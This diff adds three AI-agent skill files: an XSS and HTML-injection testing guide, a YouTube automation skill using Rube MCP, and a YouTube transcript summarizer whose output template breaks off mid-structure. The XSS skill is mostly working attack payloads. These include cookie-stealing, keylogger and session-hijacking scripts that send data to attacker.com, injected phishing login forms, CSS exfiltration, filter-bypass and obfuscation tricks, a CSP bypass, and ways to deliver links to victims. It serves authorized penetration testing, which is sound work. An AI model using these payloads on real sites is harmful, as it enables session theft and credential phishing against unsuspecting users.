@@ -1,0 +1,1868 @@
+
+
+# Skill: xss-html-injection
+
+---
+name: Cross-Site Scripting and HTML Injection Testing
+description: This skill should be used when the user asks to "test for XSS vulnerabilities", "perform cross-site scripting attacks", "identify HTML injection flaws", "exploit client-side injection vulnerabilities", "steal cookies via XSS", or "bypass content security policies". It provides comprehensive techniques for detecting, exploiting, and understanding XSS and HTML injection attack vectors in web applications.
+metadata:
+  author: zebbern
+  version: "1.1"
+---
+
+# Cross-Site Scripting and HTML Injection Testing
+
+## Purpose
+
+Execute comprehensive client-side injection vulnerability assessments on web applications to identify XSS and HTML injection flaws, demonstrate exploitation techniques for session hijacking and credential theft, and validate input sanitization and output encoding mechanisms. This skill enables systematic detection and exploitation across stored, reflected, and DOM-based attack vectors.
+
+## Inputs / Prerequisites
+
+### Required Access
+- Target web application URL with user input fields
+- Burp Suite or browser developer tools for request analysis
+- Access to create test accounts for stored XSS testing
+- Browser with JavaScript console enabled
+
+### Technical Requirements
+- Understanding of JavaScript execution in browser context
+- Knowledge of HTML DOM structure and manipulation
+- Familiarity with HTTP request/response headers
+- Understanding of cookie attributes and session management
+
+### Legal Prerequisites
+- Written authorization for security testing
+- Defined scope including target domains and features
+- Agreement on handling of any captured session data
+- Incident response procedures established
+
+## Outputs / Deliverables
+
+- XSS/HTMLi vulnerability report with severity classifications
+- Proof-of-concept payloads demonstrating impact
+- Session hijacking demonstrations (controlled environment)
+- Remediation recommendations with CSP configurations
+
+## Core Workflow
+
+### Phase 1: Vulnerability Detection
+
+#### Identify Input Reflection Points
+Locate areas where user input is reflected in responses:
+
+```
+# Common injection vectors
+- Search boxes and query parameters
+- User profile fields (name, bio, comments)
+- URL fragments and hash values
+- Error messages displaying user input
+- Form fields with client-side validation only
+- Hidden form fields and parameters
+- HTTP headers (User-Agent, Referer)
+```
+
+#### Basic Detection Testing
+Insert test strings to observe application behavior:
+
+```html
+<!-- Basic reflection test -->
+<test123>
+
+<!-- Script tag test -->
+<script>alert('XSS')</script>
+
+<!-- Event handler test -->
+<img src=x onerror=alert('XSS')>
+
+<!-- SVG-based test -->
+<svg onload=alert('XSS')>
+
+<!-- Body event test -->
+<body onload=alert('XSS')>
+```
+
+Monitor for:
+- Raw HTML reflection without encoding
+- Partial encoding (some characters escaped)
+- JavaScript execution in browser console
+- DOM modifications visible in inspector
+
+#### Determine XSS Type
+
+**Stored XSS Indicators:**
+- Input persists after page refresh
+- Other users see injected content
+- Content stored in database/filesystem
+
+**Reflected XSS Indicators:**
+- Input appears only in current response
+- Requires victim to click crafted URL
+- No persistence across sessions
+
+**DOM-Based XSS Indicators:**
+- Input processed by client-side JavaScript
+- Server response doesn't contain payload
+- Exploitation occurs entirely in browser
+
+### Phase 2: Stored XSS Exploitation
+
+#### Identify Storage Locations
+Target areas with persistent user content:
+
+```
+- Comment sections and forums
+- User profile fields (display name, bio, location)
+- Product reviews and ratings
+- Private messages and chat systems
+- File upload metadata (filename, description)
+- Configuration settings and preferences
+```
+
+#### Craft Persistent Payloads
+
+```html
+<!-- Cookie stealing payload -->
+<script>
+document.location='http://attacker.com/steal?c='+document.cookie
+</script>
+
+<!-- Keylogger injection -->
+<script>
+document.onkeypress=function(e){
+  new Image().src='http://attacker.com/log?k='+e.key;
+}
+</script>
+
+<!-- Session hijacking -->
+<script>
+fetch('http://attacker.com/capture',{
+  method:'POST',
+  body:JSON.stringify({cookies:document.cookie,url:location.href})
+})
+</script>
+
+<!-- Phishing form injection -->
+<div id="login">
+<h2>Session Expired - Please Login</h2>
+<form action="http://attacker.com/phish" method="POST">
+Username: <input name="user"><br>
+Password: <input type="password" name="pass"><br>
+<input type="submit" value="Login">
+</form>
+</div>
+```
+
+### Phase 3: Reflected XSS Exploitation
+
+#### Construct Malicious URLs
+Build URLs containing XSS payloads:
+
+```
+# Basic reflected payload
+https://target.com/search?q=<script>alert(document.domain)</script>
+
+# URL-encoded payload
+https://target.com/search?q=%3Cscript%3Ealert(1)%3C/script%3E
+
+# Event handler in parameter
+https://target.com/page?name="><img src=x onerror=alert(1)>
+
+# Fragment-based (for DOM XSS)
+https://target.com/page#<script>alert(1)</script>
+```
+
+#### Delivery Methods
+Techniques for delivering reflected XSS to victims:
+
+```
+1. Phishing emails with crafted links
+2. Social media message distribution
+3. URL shorteners to obscure payload
+4. QR codes encoding malicious URLs
+5. Redirect chains through trusted domains
+```
+
+### Phase 4: DOM-Based XSS Exploitation
+
+#### Identify Vulnerable Sinks
+Locate JavaScript functions that process user input:
+
+```javascript
+// Dangerous sinks
+document.write()
+document.writeln()
+element.innerHTML
+element.outerHTML
+element.insertAdjacentHTML()
+eval()
+setTimeout()
+setInterval()
+Function()
+location.href
+location.assign()
+location.replace()
+```
+
+#### Identify Sources
+Locate where user-controlled data enters the application:
+
+```javascript
+// User-controllable sources
+location.hash
+location.search
+location.href
+document.URL
+document.referrer
+window.name
+postMessage data
+localStorage/sessionStorage
+```
+
+#### DOM XSS Payloads
+
+```javascript
+// Hash-based injection
+https://target.com/page#<img src=x onerror=alert(1)>
+
+// URL parameter injection (processed client-side)
+https://target.com/page?default=<script>alert(1)</script>
+
+// PostMessage exploitation
+// On attacker page:
+<iframe src="https://target.com/vulnerable"></iframe>
+<script>
+frames[0].postMessage('<img src=x onerror=alert(1)>','*');
+</script>
+```
+
+### Phase 5: HTML Injection Techniques
+
+#### Reflected HTML Injection
+Modify page appearance without JavaScript:
+
+```html
+<!-- Content injection -->
+<h1>SITE HACKED</h1>
+
+<!-- Form hijacking -->
+<form action="http://attacker.com/capture">
+<input name="credentials" placeholder="Enter password">
+<button>Submit</button>
+</form>
+
+<!-- CSS injection for data exfiltration -->
+<style>
+input[value^="a"]{background:url(http://attacker.com/a)}
+input[value^="b"]{background:url(http://attacker.com/b)}
+</style>
+
+<!-- iframe injection -->
+<iframe src="http://attacker.com/phishing" style="position:absolute;top:0;left:0;width:100%;height:100%"></iframe>
+```
+
+#### Stored HTML Injection
+Persistent content manipulation:
+
+```html
+<!-- Marquee disruption -->
+<marquee>Important Security Notice: Your account is compromised!</marquee>
+
+<!-- Style override -->
+<style>body{background:red !important;}</style>
+
+<!-- Hidden content with CSS -->
+<div style="position:fixed;top:0;left:0;width:100%;background:white;z-index:9999;">
+Fake login form or misleading content here
+</div>
+```
+
+### Phase 6: Filter Bypass Techniques
+
+#### Tag and Attribute Variations
+
+```html
+<!-- Case variation -->
+<ScRiPt>alert(1)</sCrIpT>
+<IMG SRC=x ONERROR=alert(1)>
+
+<!-- Alternative tags -->
+<svg/onload=alert(1)>
+<body/onload=alert(1)>
+<marquee/onstart=alert(1)>
+<details/open/ontoggle=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+
+<!-- Malformed tags -->
+<img src=x onerror=alert(1)//
+<img """><script>alert(1)</script>">
+```
+
+#### Encoding Bypass
+
+```html
+<!-- HTML entity encoding -->
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+
+<!-- Hex encoding -->
+<img src=x onerror=&#x61;&#x6c;&#x65;&#x72;&#x74;(1)>
+
+<!-- Unicode encoding -->
+<script>\u0061lert(1)</script>
+
+<!-- Mixed encoding -->
+<img src=x onerror=\u0061\u006cert(1)>
+```
+
+#### JavaScript Obfuscation
+
+```javascript
+// String concatenation
+<script>eval('al'+'ert(1)')</script>
+
+// Template literals
+<script>alert`1`</script>
+
+// Constructor execution
+<script>[].constructor.constructor('alert(1)')()</script>
+
+// Base64 encoding
+<script>eval(atob('YWxlcnQoMSk='))</script>
+
+// Without parentheses
+<script>alert`1`</script>
+<script>throw/a]a]/.source+onerror=alert</script>
+```
+
+#### Whitespace and Comment Bypass
+
+```html
+<!-- Tab/newline insertion -->
+<img src=x	onerror
+=alert(1)>
+
+<!-- JavaScript comments -->
+<script>/**/alert(1)/**/</script>
+
+<!-- HTML comments in attributes -->
+<img src=x onerror="alert(1)"<!--comment-->
+```
+
+## Quick Reference
+
+### XSS Detection Checklist
+```
+1. Insert <script>alert(1)</script> → Check execution
+2. Insert <img src=x onerror=alert(1)> → Check event handler
+3. Insert "><script>alert(1)</script> → Test attribute escape
+4. Insert javascript:alert(1) → Test href/src attributes
+5. Check URL hash handling → DOM XSS potential
+```
+
+### Common XSS Payloads
+
+| Context | Payload |
+|---------|---------|
+| HTML body | `<script>alert(1)</script>` |
+| HTML attribute | `"><script>alert(1)</script>` |
+| JavaScript string | `';alert(1)//` |
+| JavaScript template | `${alert(1)}` |
+| URL attribute | `javascript:alert(1)` |
+| CSS context | `</style><script>alert(1)</script>` |
+| SVG context | `<svg onload=alert(1)>` |
+
+### Cookie Theft Payload
+```javascript
+<script>
+new Image().src='http://attacker.com/c='+btoa(document.cookie);
+</script>
+```
+
+### Session Hijacking Template
+```javascript
+<script>
+fetch('https://attacker.com/log',{
+  method:'POST',
+  mode:'no-cors',
+  body:JSON.stringify({
+    cookies:document.cookie,
+    localStorage:JSON.stringify(localStorage),
+    url:location.href
+  })
+});
+</script>
+```
+
+## Constraints and Guardrails
+
+### Operational Boundaries
+- Never inject payloads that could damage production systems
+- Limit cookie/session capture to demonstration purposes only
+- Avoid payloads that could spread to unintended users (worm behavior)
+- Do not exfiltrate real user data beyond scope requirements
+
+### Technical Limitations
+- Content Security Policy (CSP) may block inline scripts
+- HttpOnly cookies prevent JavaScript access
+- SameSite cookie attributes limit cross-origin attacks
+- Modern frameworks often auto-escape outputs
+
+### Legal and Ethical Requirements
+- Written authorization required before testing
+- Report critical XSS vulnerabilities immediately
+- Handle captured credentials per data protection agreements
+- Do not use discovered vulnerabilities for unauthorized access
+
+## Examples
+
+### Example 1: Stored XSS in Comment Section
+
+**Scenario**: Blog comment feature vulnerable to stored XSS
+
+**Detection**:
+```
+POST /api/comments
+Content-Type: application/json
+
+{"body": "<script>alert('XSS')</script>", "postId": 123}
+```
+
+**Observation**: Comment renders and script executes for all viewers
+
+**Exploitation Payload**:
+```html
+<script>
+var i = new Image();
+i.src = 'https://attacker.com/steal?cookie=' + encodeURIComponent(document.cookie);
+</script>
+```
+
+**Result**: Every user viewing the comment has their session cookie sent to attacker's server.
+
+### Example 2: Reflected XSS via Search Parameter
+
+**Scenario**: Search results page reflects query without encoding
+
+**Vulnerable URL**:
+```
+https://shop.example.com/search?q=test
+```
+
+**Detection Test**:
+```
+https://shop.example.com/search?q=<script>alert(document.domain)</script>
+```
+
+**Crafted Attack URL**:
+```
+https://shop.example.com/search?q=%3Cimg%20src=x%20onerror=%22fetch('https://attacker.com/log?c='+document.cookie)%22%3E
+```
+
+**Delivery**: URL sent via phishing email to target user.
+
+### Example 3: DOM-Based XSS via Hash Fragment
+
+**Scenario**: JavaScript reads URL hash and inserts into DOM
+
+**Vulnerable Code**:
+```javascript
+document.getElementById('welcome').innerHTML = 'Hello, ' + location.hash.slice(1);
+```
+
+**Attack URL**:
+```
+https://app.example.com/dashboard#<img src=x onerror=alert(document.cookie)>
+```
+
+**Result**: Script executes entirely client-side; payload never touches server.
+
+### Example 4: CSP Bypass via JSONP Endpoint
+
+**Scenario**: Site has CSP but allows trusted CDN
+
+**CSP Header**:
+```
+Content-Security-Policy: script-src 'self' https://cdn.trusted.com
+```
+
+**Bypass**: Find JSONP endpoint on trusted domain:
+```html
+<script src="https://cdn.trusted.com/api/jsonp?callback=alert"></script>
+```
+
+**Result**: CSP bypassed using allowed script source.
+
+## Troubleshooting
+
+| Issue | Solutions |
+|-------|-----------|
+| Script not executing | Check CSP blocking; verify encoding; try event handlers (img, svg onerror); confirm JS enabled |
+| Payload appears but doesn't execute | Break out of attribute context with `"` or `'`; check if inside comment; test different contexts |
+| Cookies not accessible | Check HttpOnly flag; try localStorage/sessionStorage; use no-cors mode |
+| CSP blocking payloads | Find JSONP on whitelisted domains; check for unsafe-inline; test base-uri bypass |
+| WAF blocking requests | Use encoding variations; fragment payload; null bytes; case variations |
+
+
+
+# Skill: youtube-automation
+
+---
+name: youtube-automation
+description: "Automate YouTube tasks via Rube MCP (Composio): upload videos, manage playlists, search content, get analytics, and handle comments. Always search tools first for current schemas."
+requires:
+  mcp: [rube]
+---
+
+# YouTube Automation via Rube MCP
+
+Automate YouTube operations through Composio's YouTube toolkit via Rube MCP.
+
+## Prerequisites
+
+- Rube MCP must be connected (RUBE_SEARCH_TOOLS available)
+- Active YouTube connection via `RUBE_MANAGE_CONNECTIONS` with toolkit `youtube`
+- Always call `RUBE_SEARCH_TOOLS` first to get current tool schemas
+
+## Setup
+
+**Get Rube MCP**: Add `https://rube.app/mcp` as an MCP server in your client configuration. No API keys needed — just add the endpoint and it works.
+
+
+1. Verify Rube MCP is available by confirming `RUBE_SEARCH_TOOLS` responds
+2. Call `RUBE_MANAGE_CONNECTIONS` with toolkit `youtube`
+3. If connection is not ACTIVE, follow the returned auth link to complete Google OAuth
+4. Confirm connection status shows ACTIVE before running any workflows
+
+## Core Workflows
+
+### 1. Upload and Manage Videos
+
+**When to use**: User wants to upload a video or update video metadata
+
+**Tool sequence**:
+1. `YOUTUBE_UPLOAD_VIDEO` - Upload a new video [Required]
+2. `YOUTUBE_UPDATE_VIDEO` - Update title, description, tags, privacy [Optional]
+3. `YOUTUBE_UPDATE_THUMBNAIL` - Set a custom thumbnail [Optional]
+
+**Key parameters**:
+- `title`: Video title (max 100 characters)
+- `description`: Video description (max 5000 bytes)
+- `tags`: Array of keyword tags
+- `categoryId`: YouTube category ID (e.g., '22' for People & Blogs)
+- `privacyStatus`: 'public', 'private', or 'unlisted'
+- `videoFilePath`: Object with `{name, mimetype, s3key}` for the video file
+
+**Pitfalls**:
+- UPLOAD_VIDEO consumes high quota; prefer UPDATE_VIDEO for metadata-only changes
+- videoFilePath must be an object with s3key, not a raw file path or URL
+- Tags total must not exceed 500 characters including separators
+- Angle brackets `< >` in tags are automatically stripped
+- Description limit is 5000 bytes, not characters (multibyte chars count more)
+
+### 2. Search YouTube Content
+
+**When to use**: User wants to find videos, channels, or playlists
+
+**Tool sequence**:
+1. `YOUTUBE_SEARCH_YOU_TUBE` - Search for content [Required]
+2. `YOUTUBE_VIDEO_DETAILS` - Get full details for a specific video [Optional]
+3. `YOUTUBE_GET_VIDEO_DETAILS_BATCH` - Get details for multiple videos [Optional]
+
+**Key parameters**:
+- `q`: Search query (supports exact phrases, exclusions, channel handles)
+- `type`: 'video', 'channel', or 'playlist'
+- `maxResults`: Results per page (1-50)
+- `pageToken`: For pagination
+
+**Pitfalls**:
+- Search endpoint only returns 'snippet' part; use VIDEO_DETAILS for statistics
+- Search results are capped at 500 total items
+- Search has higher quota cost (100 units) vs list endpoints (1 unit)
+- BATCH video details practical limit is ~50 IDs per call; chunk larger sets
+
+### 3. Manage Playlists
+
+**When to use**: User wants to create playlists or manage playlist contents
+
+**Tool sequence**:
+1. `YOUTUBE_LIST_USER_PLAYLISTS` - List user's existing playlists [Optional]
+2. `YOUTUBE_CREATE_PLAYLIST` - Create a new playlist [Optional]
+3. `YOUTUBE_ADD_VIDEO_TO_PLAYLIST` - Add a video to a playlist [Optional]
+4. `YOUTUBE_LIST_PLAYLIST_ITEMS` - List videos in a playlist [Optional]
+
+**Key parameters**:
+- `playlistId`: Playlist ID ('PL...' for user-created, 'UU...' for uploads)
+- `part`: Resource parts to include (e.g., 'snippet,contentDetails')
+- `maxResults`: Items per page (1-50)
+- `pageToken`: Pagination token from previous response
+
+**Pitfalls**:
+- Do NOT pass channel IDs ('UC...') as playlist IDs; convert 'UC' to 'UU' for uploads
+- Large playlists require pagination via pageToken; follow nextPageToken until absent
+- items[].id is not the videoId; use items[].snippet.resourceId.videoId
+- Creating duplicate playlist names is allowed; check existing playlists first
+
+### 4. Get Channel and Video Analytics
+
+**When to use**: User wants to analyze channel performance or video metrics
+
+**Tool sequence**:
+1. `YOUTUBE_GET_CHANNEL_ID_BY_HANDLE` - Resolve a handle to channel ID [Prerequisite]
+2. `YOUTUBE_GET_CHANNEL_STATISTICS` - Get channel subscriber/view/video counts [Required]
+3. `YOUTUBE_LIST_CHANNEL_VIDEOS` - List all videos from a channel [Optional]
+4. `YOUTUBE_GET_VIDEO_DETAILS_BATCH` - Get per-video statistics [Optional]
+5. `YOUTUBE_GET_CHANNEL_ACTIVITIES` - Get recent channel activities [Optional]
+
+**Key parameters**:
+- `channelId`: Channel ID ('UC...'), handle ('@handle'), or 'me'
+- `forHandle`: Channel handle (e.g., '@Google')
+- `id`: Comma-separated video IDs for batch details
+- `parts`: Resource parts to include (e.g., 'snippet,statistics')
+
+**Pitfalls**:
+- Channel statistics are lifetime totals, not per-period
+- BATCH video details may return fewer items than requested for private/deleted videos
+- Response data may be nested under `data` or `data_preview`; parse defensively
+- contentDetails.duration uses ISO 8601 format (e.g., 'PT4M13S')
+
+### 5. Manage Subscriptions and Comments
+
+**When to use**: User wants to subscribe to channels or view video comments
+
+**Tool sequence**:
+1. `YOUTUBE_SUBSCRIBE_CHANNEL` - Subscribe to a channel [Optional]
+2. `YOUTUBE_UNSUBSCRIBE_CHANNEL` - Unsubscribe from a channel [Optional]
+3. `YOUTUBE_LIST_USER_SUBSCRIPTIONS` - List subscriptions [Optional]
+4. `YOUTUBE_LIST_COMMENT_THREADS` - List comments on a video [Optional]
+
+**Key parameters**:
+- `channelId`: Channel to subscribe/unsubscribe
+- `videoId`: Video ID for comment threads
+- `maxResults`: Results per page
+- `pageToken`: Pagination token
+
+**Pitfalls**:
+- Subscribing to an already-subscribed channel may return an error
+- Comment threads return top-level comments with up to 5 replies each
+- Comments may be disabled on some videos
+- Unsubscribe requires the subscription ID, not the channel ID
+
+## Common Patterns
+
+### Channel ID Resolution
+
+**Handle to Channel ID**:
+```
+1. Call YOUTUBE_GET_CHANNEL_ID_BY_HANDLE with '@handle'
+2. Extract channelId from response
+3. Use in subsequent channel operations
+```
+
+**Uploads Playlist**:
+```
+1. Get channel ID (starts with 'UC')
+2. Replace 'UC' prefix with 'UU' to get uploads playlist ID
+3. Use with LIST_PLAYLIST_ITEMS to enumerate all videos
+```
+
+### Pagination
+
+- Set `maxResults` (max 50 per page)
+- Check response for `nextPageToken`
+- Pass token as `pageToken` in next request
+- Continue until `nextPageToken` is absent
+
+### Batch Video Details
+
+- Collect video IDs from search or playlist listings
+- Chunk into groups of ~50 IDs
+- Call GET_VIDEO_DETAILS_BATCH per chunk
+- Merge results across chunks
+
+## Known Pitfalls
+
+**Quota Management**:
+- YouTube API has a daily quota limit (default 10,000 units)
+- Upload = 1600 units; search = 100 units; list = 1 unit
+- Prefer list endpoints over search when possible
+- Monitor quota usage to avoid hitting daily limits
+
+**ID Formats**:
+- Video IDs: 11-character alphanumeric strings
+- Channel IDs: Start with 'UC' followed by 22 characters
+- Playlist IDs: Start with 'PL' (user) or 'UU' (uploads)
+- Do not confuse channel IDs with playlist IDs
+
+**Thumbnails**:
+- Custom thumbnails require channel phone verification
+- Must be JPG, PNG, or GIF; under 2MB
+- Recommended: 1280x720 resolution (16:9 aspect ratio)
+
+**Response Parsing**:
+- Statistics values are returned as strings, not integers; cast before math
+- Duration uses ISO 8601 format (PT#H#M#S)
+- Batch responses may wrap data under different keys
+
+## Quick Reference
+
+| Task | Tool Slug | Key Params |
+|------|-----------|------------|
+| Upload video | YOUTUBE_UPLOAD_VIDEO | title, description, tags, categoryId, privacyStatus, videoFilePath |
+| Update video | YOUTUBE_UPDATE_VIDEO | video_id, title, description, tags |
+| Set thumbnail | YOUTUBE_UPDATE_THUMBNAIL | videoId, thumbnailUrl |
+| Search YouTube | YOUTUBE_SEARCH_YOU_TUBE | q, type, maxResults |
+| Video details | YOUTUBE_VIDEO_DETAILS | id, part |
+| Batch video details | YOUTUBE_GET_VIDEO_DETAILS_BATCH | id, parts |
+| List playlists | YOUTUBE_LIST_USER_PLAYLISTS | maxResults, pageToken |
+| Create playlist | YOUTUBE_CREATE_PLAYLIST | (check schema) |
+| Add to playlist | YOUTUBE_ADD_VIDEO_TO_PLAYLIST | (check schema) |
+| List playlist items | YOUTUBE_LIST_PLAYLIST_ITEMS | playlistId, maxResults |
+| Channel statistics | YOUTUBE_GET_CHANNEL_STATISTICS | id/forHandle/mine |
+| List channel videos | YOUTUBE_LIST_CHANNEL_VIDEOS | channelId, maxResults |
+| Channel ID by handle | YOUTUBE_GET_CHANNEL_ID_BY_HANDLE | channel_handle |
+| Subscribe | YOUTUBE_SUBSCRIBE_CHANNEL | channelId |
+| List subscriptions | YOUTUBE_LIST_USER_SUBSCRIPTIONS | (check schema) |
+| List comments | YOUTUBE_LIST_COMMENT_THREADS | videoId |
+| Channel activities | YOUTUBE_GET_CHANNEL_ACTIVITIES | (check schema) |
+
+
+
+# Skill: youtube-summarizer
+
+---
+name: youtube-summarizer
+description: "Extract transcripts from YouTube videos and generate comprehensive, detailed summaries using intelligent analysis frameworks"
+version: 1.2.1
+author: Eric Andrade
+created: 2025-02-01
+updated: 2026-02-04
+platforms: [github-copilot-cli, claude-code, codex]
+category: content
+tags: [video, summarization, transcription, youtube, content-analysis]
+risk: safe
+---
+
+# youtube-summarizer
+
+## Purpose
+
+This skill extracts transcripts from YouTube videos and generates comprehensive, verbose summaries using the STAR + R-I-S-E framework. It validates video availability, extracts transcripts using the `youtube-transcript-api` Python library, and produces detailed documentation capturing all insights, arguments, and key points.
+
+The skill is designed for users who need thorough content analysis and reference documentation from educational videos, lectures, tutorials, or informational content.
+
+## When to Use This Skill
+
+This skill should be used when:
+
+- User provides a YouTube video URL and wants a detailed summary
+- User needs to document video content for reference without rewatching
+- User wants to extract insights, key points, and arguments from educational content
+- User needs transcripts from YouTube videos for analysis
+- User asks to "summarize", "resume", or "extract content" from YouTube videos
+- User wants comprehensive documentation prioritizing completeness over brevity
+
+## Step 0: Discovery & Setup
+
+Before processing videos, validate the environment and dependencies:
+
+```bash
+# Check if youtube-transcript-api is installed
+python3 -c "import youtube_transcript_api" 2>/dev/null
+if [ $? -ne 0 ]; then
+    echo "⚠️  youtube-transcript-api not found"
+    # Offer to install
+fi
+
+# Check Python availability
+if ! command -v python3 &>/dev/null; then
+    echo "❌ Python 3 is required but not installed"
+    exit 1
+fi
+```
+
+**Ask the user if dependency is missing:**
+
+```
+youtube-transcript-api is required but not installed.
+
+Would you like to install it now?
+- [ ] Yes - Install with pip (pip install youtube-transcript-api)
+- [ ] No - I'll install it manually
+```
+
+**If user selects "Yes":**
+
+```bash
+pip install youtube-transcript-api
+```
+
+**Verify installation:**
+
+```bash
+python3 -c "import youtube_transcript_api; print('✅ youtube-transcript-api installed successfully')"
+```
+
+## Main Workflow
+
+### Progress Tracking Guidelines
+
+Throughout the workflow, display a visual progress gauge before each step to keep the user informed. The gauge format is:
+
+```bash
+echo "[████░░░░░░░░░░░░░░░░] 20% - Step 1/5: Validating URL"
+```
+
+**Format specifications:**
+- 20 characters wide (use █ for filled, ░ for empty)
+- Percentage increments: Step 1=20%, Step 2=40%, Step 3=60%, Step 4=80%, Step 5=100%
+- Step counter showing current/total (e.g., "Step 3/5")
+- Brief description of current phase
+
+**Display the initial status box before Step 1:**
+
+```
+╔══════════════════════════════════════════════════════════════╗
+║     📹  YOUTUBE SUMMARIZER - Processing Video                ║
+╠══════════════════════════════════════════════════════════════╣
+║ → Step 1: Validating URL                 [IN PROGRESS]       ║
+║ ○ Step 2: Checking Availability                              ║
+║ ○ Step 3: Extracting Transcript                              ║
+║ ○ Step 4: Generating Summary                                 ║
+║ ○ Step 5: Formatting Output                                  ║
+╠══════════════════════════════════════════════════════════════╣
+║ Progress: ██████░░░░░░░░░░░░░░░░░░░░░░░░  20%               ║
+╚══════════════════════════════════════════════════════════════╝
+```
+
+### Step 1: Validate YouTube URL
+
+**Objective:** Extract video ID and validate URL format.
+
+**Supported URL Formats:**
+- `https://www.youtube.com/watch?v=VIDEO_ID`
+- `https://youtube.com/watch?v=VIDEO_ID`
+- `https://youtu.be/VIDEO_ID`
+- `https://m.youtube.com/watch?v=VIDEO_ID`
+
+**Actions:**
+
+```bash
+# Extract video ID using regex or URL parsing
+URL="$USER_PROVIDED_URL"
+
+# Pattern 1: youtube.com/watch?v=VIDEO_ID
+if echo "$URL" | grep -qE 'youtube\.com/watch\?v='; then
+    VIDEO_ID=$(echo "$URL" | sed -E 's/.*[?&]v=([^&]+).*/\1/')
+# Pattern 2: youtu.be/VIDEO_ID  
+elif echo "$URL" | grep -qE 'youtu\.be/'; then
+    VIDEO_ID=$(echo "$URL" | sed -E 's/.*youtu\.be\/([^?]+).*/\1/')
+else
+    echo "❌ Invalid YouTube URL format"
+    exit 1
+fi
+
+echo "📹 Video ID extracted: $VIDEO_ID"
+```
+
+**If URL is invalid:**
+
+```
+❌ Invalid YouTube URL
+
+Please provide a valid YouTube URL in one of these formats:
+- https://www.youtube.com/watch?v=VIDEO_ID
+- https://youtu.be/VIDEO_ID
+
+Example: https://www.youtube.com/watch?v=dQw4w9WgXcQ
+```
+
+### Step 2: Check Video & Transcript Availability
+
+**Progress:**
+```bash
+echo "[████████░░░░░░░░░░░░] 40% - Step 2/5: Checking Availability"
+```
+
+**Objective:** Verify video exists and transcript is accessible.
+
+**Actions:**
+
+```python
+from youtube_transcript_api import YouTubeTranscriptApi, TranscriptsDisabled, NoTranscriptFound
+import sys
+
+video_id = sys.argv[1]
+
+try:
+    # Get list of available transcripts
+    transcript_list = YouTubeTranscriptApi.list_transcripts(video_id)
+    
+    print(f"✅ Video accessible: {video_id}")
+    print("📝 Available transcripts:")
+    
+    for transcript in transcript_list:
+        print(f"  - {transcript.language} ({transcript.language_code})")
+        if transcript.is_generated:
+            print("    [Auto-generated]")
+    
+except TranscriptsDisabled:
+    print(f"❌ Transcripts are disabled for video {video_id}")
+    sys.exit(1)
+    
+except NoTranscriptFound:
+    print(f"❌ No transcript found for video {video_id}")
+    sys.exit(1)
+    
+except Exception as e:
+    print(f"❌ Error accessing video: {e}")
+    sys.exit(1)
+```
+
+**Error Handling:**
+
+| Error | Message | Action |
+|-------|---------|--------|
+| Video not found | "❌ Video does not exist or is private" | Ask user to verify URL |
+| Transcripts disabled | "❌ Transcripts are disabled for this video" | Cannot proceed |
+| No transcript available | "❌ No transcript found (not auto-generated or manually added)" | Cannot proceed |
+| Private/restricted video | "❌ Video is private or restricted" | Ask for public video |
+
+### Step 3: Extract Transcript
+
+**Progress:**
+```bash
+echo "[████████████░░░░░░░░] 60% - Step 3/5: Extracting Transcript"
+```
+
+**Objective:** Retrieve transcript in preferred language.
+
+**Actions:**
+
+```python
+from youtube_transcript_api import YouTubeTranscriptApi
+
+video_id = "VIDEO_ID"
+
+try:
+    # Try to get transcript in user's preferred language first
+    # Fall back to English if not available
+    transcript = YouTubeTranscriptApi.get_transcript(
+        video_id, 
+        languages=['pt', 'en']  # Prefer Portuguese, fallback to English
+    )
+    
+    # Combine transcript segments into full text
+    full_text = " ".join([entry['text'] for entry in transcript])
+    
+    # Get video metadata
+    from youtube_transcript_api import YouTubeTranscriptApi
+    transcript_list = YouTubeTranscriptApi.list_transcripts(video_id)
+    
+    print("✅ Transcript extracted successfully")
+    print(f"📊 Transcript length: {len(full_text)} characters")
+    
+    # Save to temporary file for processing
+    with open(f"/tmp/transcript_{video_id}.txt", "w") as f:
+        f.write(full_text)
+    
+except Exception as e:
+    print(f"❌ Error extracting transcript: {e}")
+    exit(1)
+```
+
+**Transcript Processing:**
+
+- Combine all transcript segments into coherent text
+- Preserve punctuation and formatting where available
+- Remove duplicate or overlapping segments (if auto-generated artifacts)
+- Store in temporary file for analysis
+
+### Step 4: Generate Comprehensive Summary
+
+**Progress:**
+```bash
+echo "[████████████████░░░░] 80% - Step 4/5: Generating Summary"
+```
+
+**Objective:** Apply enhanced STAR + R-I-S-E prompt to create detailed summary.
+
+**Prompt Applied:**
+
+Use the enhanced prompt from Phase 2 (STAR + R-I-S-E framework) with the extracted transcript as input.
+
+**Actions:**
+
+1. Load the full transcript text
+2. Apply the comprehensive summarization prompt
+3. Use AI model (Claude/GPT) to generate structured summary
+4. Ensure output follows the defined structure:
+   - Header with video metadata
+   - Executive synthesis
+   - Detailed section-by-section breakdown
+   - Key insights and conclusions
+   - Concepts and terminology
+   - Resources and references
+
+**Implementation:**
+
+```bash
+# Use the transcript file as input to the AI prompt
+TRANSCRIPT_FILE="/tmp/transcript_${VIDEO_ID}.txt"
+
+# The AI agent will:
+# 1. Read the transcript
+# 2. Apply the STAR + R-I-S-E summarization framework
+# 3. Generate comprehensive Markdown output
+# 4. Structure with headers, lists, and highlights
+
+Read "$TRANSCRIPT_FILE"  # Read transcript into context
+```
+
+Then apply the full summarization prompt (from enhanced version in Phase 2).
+
+### Step 5: Format and Present Output
+
+**Progress:**
+```bash
+echo "[████████████████████] 100% - Step 5/5: Formatting Output"
+```
+
+**Objective:** Deliver the summary in clean, well-structured Markdown.
+
+**Output Structure:**
+
+```markdown
+# [Video Title]
+
+**Canal:** [Channel Name]  
+**Duração:** [Duration]  
+**URL:** [https://youtube.com/watch?v=VIDEO_ID]  
+**Data de Publicação:** [Date if available]
+
+
+## 📝 Detailed Summary
+
+### [Topic 1]
+
+[Comprehensive explanation with examples, data, quotes...]
+
+#### [Subtopic 1.1]
+
+[Detailed breakdown...]
+
+### [Topic 2]
+
+[Continued detailed analysis...]
+
+
+## 📚 Concepts and Terminology
+
+- **[Term 1]:** [Definition and context]
+- **[Term 2]:** [Definition and context]
+
+
+## 📌 Conclusion
+
+[Final synthesis and takeaways]
+
+
+### **Example 2: Missing Dependency**
+
+**User Input:**
+```
+claude> summarize this youtube video https://youtu.be/abc123
+```
+
+**Skill Response:**
+
+```
+⚠️  youtube-transcript-api not installed
+
+This skill requires the Python library 'youtube-transcript-api'.
+
+Would you like me to install it now?
+- [ ] Yes - Install with pip
+- [ ] No - I'll install manually
+```
+
